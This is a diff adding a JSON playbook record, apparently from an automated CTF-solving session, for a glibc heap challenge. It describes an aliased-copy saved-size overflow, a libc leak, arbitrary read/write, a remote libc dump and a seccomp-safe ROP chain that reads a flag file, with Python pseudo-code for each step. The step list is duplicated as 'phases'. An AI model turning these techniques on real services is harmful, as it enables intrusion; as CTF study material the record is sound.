@@ -1,0 +1,460 @@
+{
+  "schema_version": "2.0",
+  "record_scope": "technique",
+  "search_visibility": "technique",
+  "aliases": [],
+  "related_techniques": [],
+  "required_evidence": [
+    {
+      "kind": "artifact",
+      "description": "ELF menu binary with a struct copy/alias command and a free command",
+      "required": true,
+      "source": ""
+    },
+    {
+      "kind": "leak",
+      "description": "libc pointer from a freed unsorted chunk read through the alias",
+      "required": true,
+      "source": ""
+    },
+    {
+      "kind": "target",
+      "description": "Authorized service endpoint (TCP/TLS) running the binary",
+      "required": true,
+      "source": ""
+    },
+    {
+      "kind": "seccomp",
+      "description": "Allow-list filter permitting open/read/write but not execve",
+      "required": false,
+      "source": ""
+    }
+  ],
+  "prerequisite_checks": [],
+  "tool_details": [],
+  "expected_results": {
+    "success_criteria": [],
+    "artifacts": [],
+    "confidence": ""
+  },
+  "failure_modes": [],
+  "difficulty_rationale": "",
+  "estimated_time": {
+    "min_minutes": 25,
+    "max_minutes": 90,
+    "notes": "Most time is the remote libc image dump and chain debugging; heap choreography is quick once the alias offset is known."
+  },
+  "secrets_policy": {
+    "scope": "technique",
+    "contains_live_secrets": false,
+    "redaction": "flags,credentials,tokens,private_keys",
+    "challenge_context_ref": ""
+  },
+  "challenge_context": {},
+  "quality_flags": [],
+  "id": "pwn-aliased-rubbing-saved-size-overflow-remote-libc-dump",
+  "technique_id": "TECH-5022CA211B2B1B93",
+  "name": "Aliased-object saved-size heap overflow to adjacent struct takeover, remote libc image dump, environ/stack ROP",
+  "category": "pwn",
+  "schema_category": "",
+  "subcategory": "heap_uaf",
+  "platform": "glibc menu-driven heap challenge (KOH KER, AICA CTF)",
+  "difficulty": "hard",
+  "os": "",
+  "services": [],
+  "technologies": [
+    "glibc",
+    "seccomp-BPF",
+    "x86-64 ROP",
+    "TLS socket service"
+  ],
+  "description": "A 'press/stamp' command shallow-copies a heap object, so the copy aliases the original data buffer and stores the original capacity. Freeing the original leaves the alias dangling; re-allocating a smaller chunk at the same address makes the alias's saved capacity an out-of-bounds write into the split remainder. Choosing the re-allocation so the next rubbing object is carved from that remainder lets one re-ink call overwrite the adjacent object's {size, data, count} fields. The corrupted rubbing then provides arbitrary read (trace) and arbitrary write (re-ink). Because the target may run an unexpected libc build, dump the mapped libc image through the same arbitrary read, derive exact gadget/symbol offsets, read environ, scan the stack for main's saved return address, and ROP inside the seccomp allow-list.",
+  "concept": "Turn an aliasing copy plus saved-capacity size confusion into arbitrary read/write, then leak libc/stack without trusting build offsets and run a seccomp-safe open/read/write chain.",
+  "objective": "Turn an aliasing copy plus saved-capacity size confusion into arbitrary read/write, then leak libc/stack without trusting build offsets and run a seccomp-safe open/read/write chain.",
+  "prerequisites": [],
+  "indicators": [
+    "A copy/stamp command that duplicates a struct containing {size, data_ptr, length} without deep-copying data",
+    "A free command frees the original data buffer while the copy remains in a separate array",
+    "An edit/re-ink command bounds the write by the copy's saved size, not the live chunk size",
+    "Seccomp filter whose default action is kill and whose allow-list contains open/openat/read/write but not execve",
+    "Provided binary imports only a libc version floor (e.g. GLIBC_2.38) while the remote runs a newer/different build"
+  ],
+  "flag_method": {
+    "method": "ROP open(path)/read/write under the seccomp allow-list and read the flag file from the service's working directory",
+    "location": "remote file opened by the exploited process",
+    "format": "PREFIX{placeholder_body}"
+  },
+  "lessons_learned": [
+    "An aliasing struct copy plus a saved capacity is a size-confusion primitive even without a direct overflow in the allocator request.",
+    "The split remainder of an unsorted chunk becomes the next 0x30 object allocation; the first re-allocation is the victim slot.",
+    "Never trust the libc implied by the compiler string. The remote ran vanilla glibc 2.44 while the binary was built with Ubuntu 24.04 tooling; the arena low bits matched two builds and the ELF scan was needed to disambiguate.",
+    "Dumping the mapped libc through the same arbitrary read gives exact gadgets/symbols and avoids guessing patch-level offsets.",
+    "The saved return address of main is a libc pointer only ~0x100-0x400 below environ in a small environment; a larger remote environment pushes it further, so dump a wide range.",
+    "pop rsi; pop r15; ret and syscall; ret can be absent as clean gadgets; use the pop r15 variant and the shortest syscall;ret sequence found in the dumped image."
+  ],
+  "negative_results": [],
+  "source": {
+    "repository": "local",
+    "author": "ctf-hunter session",
+    "retrieved_at": "2026-12-04"
+  },
+  "source_urls": [],
+  "source_repository": "local",
+  "author": "ctf-hunter session",
+  "license": "",
+  "verification": {
+    "status": "tested",
+    "tested": true,
+    "notes": "Validated locally against Ubuntu glibc 2.43 and then against the live remote (vanilla glibc 2.44) where the flag was read by the exploited process. No live flag stored.",
+    "evidence": "Leak fd==bk page-aligned; ELF magic at corrected base; environ value 0x7fff...; unique libc+main_ret qword on the stack; 0xdeadbeef overwrite produced SIGSEGV; remote ORW printed the flag file.",
+    "method": "",
+    "independent": false,
+    "reproduced_at": "",
+    "evidence_level": "",
+    "reviewer": "",
+    "updated_at": "2026-12-04T07:34:29.666505+00:00"
+  },
+  "validation_status": "partially_verified",
+  "validation_notes": "Validated locally against Ubuntu glibc 2.43 and then against the live remote (vanilla glibc 2.44) where the flag was read by the exploited process. No live flag stored. Leak fd==bk page-aligned; ELF magic at corrected base; environ value 0x7fff...; unique libc+main_ret qword on the stack; 0xdeadbeef overwrite produced SIGSEGV; remote ORW printed the flag file.",
+  "when": {
+    "signals": [
+      "menu verbs create/copy/free/edit where copy is a 0x20-byte struct memcpy",
+      "free leaves an alias with data pointer and capacity",
+      "malloc(request<=0x1000) split from a previously freed unsorted chunk",
+      "seccomp allows rt_sigreturn/open/read/write but denies execve"
+    ],
+    "services": [],
+    "os": "Linux",
+    "not_for": []
+  },
+  "steps": [
+    {
+      "id": "map-object-and-alias",
+      "order": 1,
+      "phase": "analysis",
+      "title": "Map the object and prove the alias",
+      "action": "Reverse the menu handlers. Identify the struct layout (tier/size=capacity/data_ptr/length), the command that memcpy's it into a new 0x20 chunk, and the free path. Confirm the copy array and original array are separate and that free() clears only the original slot.",
+      "purpose": "",
+      "precondition": "",
+      "tools": [
+        ""
+      ],
+      "command": "r2 -q -A -c 'afl; s main; pdf' ./chal",
+      "commands": [
+        {
+          "shell": "r2 -q -A -c 'afl; s main; pdf' ./chal",
+          "description": "",
+          "expected": "Copy command does malloc(0x20)+memcpy(32) from the source struct; free command does free(src->data); free(src) and compacts its own array."
+        }
+      ],
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "Copy command does malloc(0x20)+memcpy(32) from the source struct; free command does free(src->data); free(src) and compacts its own array.",
+      "evidence": "",
+      "success_criteria": [],
+      "next_step": "",
+      "fallback": "Use Ghidra headless or step the handlers in gdb with breakpoints on malloc/free.",
+      "failure_alternatives": [],
+      "timeout_seconds": 0,
+      "risk": "low"
+    },
+    {
+      "id": "unsorted-leak",
+      "order": 2,
+      "phase": "exploitation",
+      "title": "Leak libc from the aliased freed slab",
+      "action": "Create a large slab (>0x410) so free() lands in the unsorted bin, press it to create the alias, allocate a guard chunk after it so it cannot merge with top, then free the original and read the alias. The first 16 bytes are fd/bk = main_arena+0x60.",
+      "purpose": "",
+      "precondition": "",
+      "tools": [
+        ""
+      ],
+      "command": "",
+      "commands": [],
+      "code": "# pseudo-sequence\ncarve(0, 0x1000, 0x1000, b'A'*0x1000)\npress(0)                 # alias rubbing 0\ncarve(0, 0x20, 0x20, b'G'*0x20)  # guard\nfree_stela(0)\ntrace_rubbing(0)         # recv 0x1000; qword0 == qword1 == libc arena ptr",
+      "language": "python",
+      "tool": "",
+      "expected": "fd == bk and (fd - candidate_arena_offset) is page aligned.",
+      "evidence": "",
+      "success_criteria": [],
+      "next_step": "",
+      "fallback": "If fd is 0x41.. or zero, the slab merged with top; add a guard allocation or use a larger slab.",
+      "failure_alternatives": [],
+      "timeout_seconds": 0,
+      "risk": "low"
+    },
+    {
+      "id": "split-and-victim-object",
+      "order": 3,
+      "phase": "exploitation",
+      "title": "Split the freed slab and carve the victim rubbing inside it",
+      "action": "Carve a small (0x20) stela so its data malloc takes the beginning of the unsorted slab U. Then press the new stela: with tcache 0x30 empty, the rubbing object malloc splits the remainder and lands at U+0x30, inside the old slab where the alias can reach it.",
+      "purpose": "",
+      "precondition": "",
+      "tools": [
+        ""
+      ],
+      "command": "",
+      "commands": [],
+      "code": "carve(0,0x20,0x20,b'B'*0x20)  # data at U\npress(1)                       # new rubbing object at U+0x30",
+      "language": "python",
+      "tool": "",
+      "expected": "Rubbing index 1 exists and its object is inside the old slab's address range.",
+      "evidence": "",
+      "success_criteria": [],
+      "next_step": "",
+      "fallback": "Drain the 0x30 tcache first (carve/free a few times) so the remainder, not tcache, serves the object allocation.",
+      "failure_alternatives": [],
+      "timeout_seconds": 0,
+      "risk": "low"
+    },
+    {
+      "id": "overwrite-victim-fields",
+      "order": 4,
+      "phase": "exploitation",
+      "title": "Overwrite the adjacent rubbing struct with the saved-size overflow",
+      "action": "Re-ink the old alias with exactly the original capacity. Pad 0x30 bytes, then write the victim's tier, huge capacity, target pointer and read count. Use trace on the victim for arbitrary read and re-ink on the victim for arbitrary write.",
+      "purpose": "",
+      "precondition": "",
+      "tools": [
+        ""
+      ],
+      "command": "",
+      "commands": [],
+      "code": "payload  = b'P'*0x30\npayload += p64(0)        # tier\npayload += p64(0x8000)   # victim capacity\npayload += p64(target)   # arbitrary address\npayload += p64(count)    # trace length\npayload += b'P'*(0x1000-len(payload))\nreink(0, payload)\ntrace_header(1); data = recv(count)      # arbitrary read\nreink_bound_setup(1, target, count); reink(1, blob)  # arbitrary write",
+      "language": "python",
+      "tool": "",
+      "expected": "trace(1) reads from the chosen target (test on a mapped address such as libc base: expect ELF magic).",
+      "evidence": "",
+      "success_criteria": [],
+      "next_step": "",
+      "fallback": "Adjust the 0x30 pad if the allocator served the object from tcache; compute the object offset from a heap pointer leak or brute-force the pad in 0x10 steps locally.",
+      "failure_alternatives": [],
+      "timeout_seconds": 0,
+      "risk": "low"
+    },
+    {
+      "id": "dump-remote-libc",
+      "order": 5,
+      "phase": "exploitation",
+      "title": "Dump the actual remote libc image instead of guessing offsets",
+      "action": "Scan down from the guessed libc base in page steps until an ELF header appears; parse e_phoff/e_phnum; dump every PT_LOAD range through the arbitrary read in large chunks and save the memory image. The executable PT_LOAD has p_offset==p_vaddr, so gadget offsets remain valid.",
+      "purpose": "",
+      "precondition": "",
+      "tools": [
+        ""
+      ],
+      "command": "",
+      "commands": [],
+      "code": "# read 0x40 at candidate base, check b'\\x7fELF'; step -0x1000 until found\nhdr = rd(base, 0x1000)\n# parse phdrs, max(vaddr+memsz), then rd() in 0x40000 chunks and concatenate\nopen('remote_libc.bin','wb').write(dump)",
+      "language": "python",
+      "tool": "",
+      "expected": "The dump contains 'GNU C Library ... version 2.xx'; ROPgadget/ropper on the dump yields valid pop/syscall offsets; nm/readelf show symbols.",
+      "evidence": "",
+      "success_criteria": [],
+      "next_step": "",
+      "fallback": "If ELF is not found downward, scan upward or use the build-id note from PT_NOTE to fetch the matching package.",
+      "failure_alternatives": [],
+      "timeout_seconds": 0,
+      "risk": "low"
+    },
+    {
+      "id": "environ-stack-ret2orw",
+      "order": 6,
+      "phase": "exploitation",
+      "title": "environ -> stack saved RIP -> seccomp-safe ORW ROP",
+      "action": "Resolve environ from the dumped libc's dynamic symbols, read it through the arbitrary read, then dump a large region below environ and search for the return address into __libc_start_call_main (located by scanning the dump for the call *-0x88(%rbp) pattern). Write the ROP chain at that slot and trigger the normal exit/descend path.",
+      "purpose": "",
+      "precondition": "",
+      "tools": [
+        ""
+      ],
+      "command": "",
+      "commands": [],
+      "code": "env = u64(rd(libc+environ_off, 8))\ndump = rd(env-0x20000, 0x20000)\nR = env-0x20000+dump.find(p64(libc+main_ret_off))\n# open(path,0); read(3,buf,0x200); write(1,buf,0x200); exit\nwrite_chain(R, chain, path=b'flag')",
+      "language": "python",
+      "tool": "",
+      "expected": "The service prints the file contents after the descend message. Try short names first (flag, /flag) before flag.txt.",
+      "evidence": "",
+      "success_criteria": [],
+      "next_step": "",
+      "fallback": "If no return address is found, extend the dump; if the chain dies, verify pop rsi gadget extra pops and syscall;ret offsets from the dumped image.",
+      "failure_alternatives": [],
+      "timeout_seconds": 0,
+      "risk": "low"
+    }
+  ],
+  "phases": [
+    {
+      "id": "map-object-and-alias",
+      "order": 1,
+      "phase": "analysis",
+      "title": "Map the object and prove the alias",
+      "action": "Reverse the menu handlers. Identify the struct layout (tier/size=capacity/data_ptr/length), the command that memcpy's it into a new 0x20 chunk, and the free path. Confirm the copy array and original array are separate and that free() clears only the original slot.",
+      "purpose": "",
+      "precondition": "",
+      "tools": [
+        ""
+      ],
+      "command": "r2 -q -A -c 'afl; s main; pdf' ./chal",
+      "commands": [
+        {
+          "shell": "r2 -q -A -c 'afl; s main; pdf' ./chal",
+          "description": "",
+          "expected": "Copy command does malloc(0x20)+memcpy(32) from the source struct; free command does free(src->data); free(src) and compacts its own array."
+        }
+      ],
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "Copy command does malloc(0x20)+memcpy(32) from the source struct; free command does free(src->data); free(src) and compacts its own array.",
+      "evidence": "",
+      "success_criteria": [],
+      "next_step": "",
+      "fallback": "Use Ghidra headless or step the handlers in gdb with breakpoints on malloc/free.",
+      "failure_alternatives": [],
+      "timeout_seconds": 0,
+      "risk": "low"
+    },
+    {
+      "id": "unsorted-leak",
+      "order": 2,
+      "phase": "exploitation",
+      "title": "Leak libc from the aliased freed slab",
+      "action": "Create a large slab (>0x410) so free() lands in the unsorted bin, press it to create the alias, allocate a guard chunk after it so it cannot merge with top, then free the original and read the alias. The first 16 bytes are fd/bk = main_arena+0x60.",
+      "purpose": "",
+      "precondition": "",
+      "tools": [
+        ""
+      ],
+      "command": "",
+      "commands": [],
+      "code": "# pseudo-sequence\ncarve(0, 0x1000, 0x1000, b'A'*0x1000)\npress(0)                 # alias rubbing 0\ncarve(0, 0x20, 0x20, b'G'*0x20)  # guard\nfree_stela(0)\ntrace_rubbing(0)         # recv 0x1000; qword0 == qword1 == libc arena ptr",
+      "language": "python",
+      "tool": "",
+      "expected": "fd == bk and (fd - candidate_arena_offset) is page aligned.",
+      "evidence": "",
+      "success_criteria": [],
+      "next_step": "",
+      "fallback": "If fd is 0x41.. or zero, the slab merged with top; add a guard allocation or use a larger slab.",
+      "failure_alternatives": [],
+      "timeout_seconds": 0,
+      "risk": "low"
+    },
+    {
+      "id": "split-and-victim-object",
+      "order": 3,
+      "phase": "exploitation",
+      "title": "Split the freed slab and carve the victim rubbing inside it",
+      "action": "Carve a small (0x20) stela so its data malloc takes the beginning of the unsorted slab U. Then press the new stela: with tcache 0x30 empty, the rubbing object malloc splits the remainder and lands at U+0x30, inside the old slab where the alias can reach it.",
+      "purpose": "",
+      "precondition": "",
+      "tools": [
+        ""
+      ],
+      "command": "",
+      "commands": [],
+      "code": "carve(0,0x20,0x20,b'B'*0x20)  # data at U\npress(1)                       # new rubbing object at U+0x30",
+      "language": "python",
+      "tool": "",
+      "expected": "Rubbing index 1 exists and its object is inside the old slab's address range.",
+      "evidence": "",
+      "success_criteria": [],
+      "next_step": "",
+      "fallback": "Drain the 0x30 tcache first (carve/free a few times) so the remainder, not tcache, serves the object allocation.",
+      "failure_alternatives": [],
+      "timeout_seconds": 0,
+      "risk": "low"
+    },
+    {
+      "id": "overwrite-victim-fields",
+      "order": 4,
+      "phase": "exploitation",
+      "title": "Overwrite the adjacent rubbing struct with the saved-size overflow",
+      "action": "Re-ink the old alias with exactly the original capacity. Pad 0x30 bytes, then write the victim's tier, huge capacity, target pointer and read count. Use trace on the victim for arbitrary read and re-ink on the victim for arbitrary write.",
+      "purpose": "",
+      "precondition": "",
+      "tools": [
+        ""
+      ],
+      "command": "",
+      "commands": [],
+      "code": "payload  = b'P'*0x30\npayload += p64(0)        # tier\npayload += p64(0x8000)   # victim capacity\npayload += p64(target)   # arbitrary address\npayload += p64(count)    # trace length\npayload += b'P'*(0x1000-len(payload))\nreink(0, payload)\ntrace_header(1); data = recv(count)      # arbitrary read\nreink_bound_setup(1, target, count); reink(1, blob)  # arbitrary write",
+      "language": "python",
+      "tool": "",
+      "expected": "trace(1) reads from the chosen target (test on a mapped address such as libc base: expect ELF magic).",
+      "evidence": "",
+      "success_criteria": [],
+      "next_step": "",
+      "fallback": "Adjust the 0x30 pad if the allocator served the object from tcache; compute the object offset from a heap pointer leak or brute-force the pad in 0x10 steps locally.",
+      "failure_alternatives": [],
+      "timeout_seconds": 0,
+      "risk": "low"
+    },
+    {
+      "id": "dump-remote-libc",
+      "order": 5,
+      "phase": "exploitation",
+      "title": "Dump the actual remote libc image instead of guessing offsets",
+      "action": "Scan down from the guessed libc base in page steps until an ELF header appears; parse e_phoff/e_phnum; dump every PT_LOAD range through the arbitrary read in large chunks and save the memory image. The executable PT_LOAD has p_offset==p_vaddr, so gadget offsets remain valid.",
+      "purpose": "",
+      "precondition": "",
+      "tools": [
+        ""
+      ],
+      "command": "",
+      "commands": [],
+      "code": "# read 0x40 at candidate base, check b'\\x7fELF'; step -0x1000 until found\nhdr = rd(base, 0x1000)\n# parse phdrs, max(vaddr+memsz), then rd() in 0x40000 chunks and concatenate\nopen('remote_libc.bin','wb').write(dump)",
+      "language": "python",
+      "tool": "",
+      "expected": "The dump contains 'GNU C Library ... version 2.xx'; ROPgadget/ropper on the dump yields valid pop/syscall offsets; nm/readelf show symbols.",
+      "evidence": "",
+      "success_criteria": [],
+      "next_step": "",
+      "fallback": "If ELF is not found downward, scan upward or use the build-id note from PT_NOTE to fetch the matching package.",
+      "failure_alternatives": [],
+      "timeout_seconds": 0,
+      "risk": "low"
+    },
+    {
+      "id": "environ-stack-ret2orw",
+      "order": 6,
+      "phase": "exploitation",
+      "title": "environ -> stack saved RIP -> seccomp-safe ORW ROP",
+      "action": "Resolve environ from the dumped libc's dynamic symbols, read it through the arbitrary read, then dump a large region below environ and search for the return address into __libc_start_call_main (located by scanning the dump for the call *-0x88(%rbp) pattern). Write the ROP chain at that slot and trigger the normal exit/descend path.",
+      "purpose": "",
+      "precondition": "",
+      "tools": [
+        ""
+      ],
+      "command": "",
+      "commands": [],
+      "code": "env = u64(rd(libc+environ_off, 8))\ndump = rd(env-0x20000, 0x20000)\nR = env-0x20000+dump.find(p64(libc+main_ret_off))\n# open(path,0); read(3,buf,0x200); write(1,buf,0x200); exit\nwrite_chain(R, chain, path=b'flag')",
+      "language": "python",
+      "tool": "",
+      "expected": "The service prints the file contents after the descend message. Try short names first (flag, /flag) before flag.txt.",
+      "evidence": "",
+      "success_criteria": [],
+      "next_step": "",
+      "fallback": "If no return address is found, extend the dump; if the chain dies, verify pop rsi gadget extra pops and syscall;ret offsets from the dumped image.",
+      "failure_alternatives": [],
+      "timeout_seconds": 0,
+      "risk": "low"
+    }
+  ],
+  "tools": [
+    "rizin/radare2",
+    "checksec",
+    "python3",
+    "sockets/ssl",
+    "ROPgadget or ropper",
+    "readelf"
+  ],
+  "playbook_type": "technique",
+  "success_count": 2,
+  "failure_count": 0,
+  "pending_review": [],
+  "created_at": "2026-12-04T07:34:29.677248+00:00",
+  "updated_at": "2026-12-04T07:34:50.961835+00:00"
+}
